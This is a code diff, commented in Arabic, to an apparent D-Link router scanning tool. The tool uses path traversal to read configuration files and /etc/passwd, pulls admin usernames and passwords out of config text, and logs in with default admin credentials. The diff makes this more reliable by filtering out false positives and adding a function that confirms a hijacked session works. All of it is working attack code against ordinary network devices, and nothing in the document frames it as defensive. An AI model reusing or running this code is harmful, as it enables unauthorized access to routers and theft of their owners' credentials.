@@ -48,20 +48,42 @@ def _dl_session(host, port, timeout=8):
     return s
 
 def _extract_creds_from_config(text):
-    """يبحث عن username/password داخل ملف الإعدادات النصي/الثنائي."""
+    """استخراج صارم — يرفض HTML والـ error pages."""
+    if not text or len(text) < 10:
+        return {}
+    head = text[:300]
+    if re.search(r'<html|<head|<body|<!doctype|<script', head, re.I):
+        return {}
+    if re.search(r'404|not found|access denied', head[:200], re.I):
+        return {}
     out = {}
-    # أنماط شائعة في ملفات D-Link csman
-    for key in ("Username", "UserName", "username", "AdminName"):
-        m = re.search(rf'["\']?{key}["\']?\s*[:=]\s*["\']([^"\']+)["\']', text)
+    for key in ("Username", "UserName", "AdminName"):
+        m = re.search(rf'^\s*["\']?{key}["\']?\s*[:=]\s*["\']?([A-Za-z0-9_.-]+)', text, re.M | re.I)
         if m: out["username"] = m.group(1); break
-    for key in ("Password", "Passwd", "password", "AdminPassword"):
-        m = re.search(rf'["\']?{key}["\']?\s*[:=]\s*["\']([^"\']*)["\']', text)
+    for key in ("Password", "Passwd", "AdminPassword"):
+        m = re.search(rf'^\s*["\']?{key}["\']?\s*[:=]\s*["\']?([^\s"\'<>{{}}]+)', text, re.M | re.I)
         if m: out["password"] = m.group(1); break
-    # بحث عام: أي سطر يحتوي admin متبوعاً بكلمة مرور
-    if "password" not in out:
-        m = re.search(r'admin[^a-zA-Z0-9]{0,20}([A-Za-z0-9@#$%^&*_.-]{3,})', text)
-        if m: out["password"] = m.group(1)
     return out
+
+
+
+
+def _dl_verify_login(s, base, timeout=8):
+    """تحقق فعلي: هل الجلسة صالحة؟ يرفض false positives."""
+    for path in ("/sysinfo.html", "/info.html", "/status.html", "/home.html"):
+        try:
+            r = s.get(f"{base}{path}", timeout=timeout, allow_redirects=False)
+            if r.status_code != 200: continue
+            txt = r.text.lower()
+            # صفحة تسجيل الدخول → فشل
+            if 'name="password"' in txt or "login.cgi" in txt:
+                return False
+            # صفحة محمية حقيقية
+            if ("firmware" in txt and "wan" in txt) or "sysinfo" in txt or "device info" in txt:
+                return True
+        except Exception:
+            continue
+    return False
 
 def _scan_target(host, port, timeout=8):
     """يفحص هدفاً واحداً ويعيد قاموساً كاملاً بالمعلومات."""
@@ -99,7 +121,10 @@ def _scan_target(host, port, timeout=8):
     for path in traversal_paths:
         try:
             r = s.get(f"{base}{path}", timeout=timeout)
-            if r.status_code == 200 and r.text and len(r.text) > 5:
+            if r.status_code == 200 and r.text and len(r.text) > 10:
+                # رفض HTML والـ error pages (تجنب false positives)
+                if re.search(r'<html|<head|<body|<!doctype', r.text[:500], re.I):
+                    continue
                 # إذا كان الملف /etc/passwd
                 if "root:" in r.text:
                     res["vulnerable"] = True
@@ -125,16 +150,19 @@ def _scan_target(host, port, timeout=8):
         except Exception:
             continue
 
-    # 3) تجربة المصادقة الافتراضية (admin/admin أو admin/فارغ)
+    # 3) تجربة المصادقة الافتراضية مع تحقق فعلي
     if not res["vulnerable"]:
-        for pwd in ("admin", ""):
+        for pwd in ("", "admin"):
             try:
-                login_data = {"username": "admin", "password": pwd}
-                r = s.post(f"{base}/login.cgi", data=login_data, timeout=timeout, allow_redirects=True)
-                # بعض الإصدارات تستخدم /cgi أو /login.htm
-                if r.status_code in (200, 302) and ("sysinfo" in r.url or "index" in r.url or "home" in r.url):
+                s2 = _dl_session(host, port, timeout)
+                r = s2.post(f"{s2.base}/login.cgi",
+                            data={"username":"admin","password":pwd},
+                            timeout=timeout, allow_redirects=True)
+                # لا يكفي 200/302 — يجب أن تكون الجلسة صالحة فعلاً
+                if r.status_code in (200, 302) and _dl_verify_login(s2, s2.base, timeout):
                     res["username"] = "admin"; res["password"] = pwd
-                    res["vulnerable"] = True; res["source"] = "default credentials"
+                    res["vulnerable"] = True
+                    res["source"] = "default credentials (verified)"
                     break
             except Exception:
                 continue
